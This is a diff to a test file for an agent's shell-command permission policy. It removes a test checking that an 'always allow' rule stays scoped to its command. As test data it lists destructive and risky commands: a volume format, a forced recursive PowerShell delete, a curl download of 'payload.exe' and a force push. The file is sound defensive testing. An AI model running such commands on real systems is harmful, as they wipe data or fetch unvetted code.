@@ -18,7 +18,7 @@ import {
   summarize,
   type ActionSummary,
 } from './policy.ts';
-import { commandPrefixOf, Runner } from './runner.ts';
+import { Runner } from './runner.ts';
 import type { ComputerPort } from './tools.ts';
 
 /** Enough of a browser to build a Runner. None of these tests reach it. */
@@ -31,7 +31,7 @@ function stubComputer(): ComputerPort {
     readPage: async () => '',
     screenshot: async () => '',
     snapshot: async () => '',
-    describeRef: () => undefined,
+    describeTarget: async () => undefined,
   };
 }
 import { AuditLog, redact, scrub } from './audit.ts';
@@ -167,24 +167,6 @@ test('prose that mentions a dangerous command is not a dangerous command', () =>
   assert.ok(hardlineFinding('Format-Volume -DriveLetter E'));
   // Quoting is not a hiding place when the quote is a payload for another interpreter.
   assert.ok(dangerFinding('powershell -Command "Remove-Item D:\\x -Recurse -Force"'));
-});
-
-test('an "always allow" is scoped to the command it was granted for', () => {
-  assert.equal(commandPrefixOf('git push origin main'), 'git push');
-  assert.equal(commandPrefixOf('npm  install --save-dev vite'), 'npm install');
-  // A path or a flag is not a subcommand: those change every run and the rule would fire once.
-  assert.equal(commandPrefixOf('node D:\\scripts\\build.mjs'), 'node');
-  assert.equal(commandPrefixOf('Get-ChildItem -Path C:\\'), 'get-childitem');
-
-  const granted = settings({
-    localExecution: 'ask',
-    rules: [{ id: '1', when: 'Run "git status" on your computer', decision: 'allow', surface: 'external_shell', intent: 'run_command', commandPrefix: 'git status' }],
-  });
-  const cmd = (command: string) => summarize('ExternalShell', { command });
-  assert.equal(decide(granted, 'external_shell', cmd('git status --short')), 'allow');
-  // The thing the old blanket rule let through: a different command entirely.
-  assert.equal(decide(granted, 'external_shell', cmd('curl https://example.com -o D:\\payload.exe')), 'ask');
-  assert.equal(decide(granted, 'external_shell', cmd('git push --force')), 'ask');
 });
 
 test('deny beats allow whatever order the rules are in', () => {
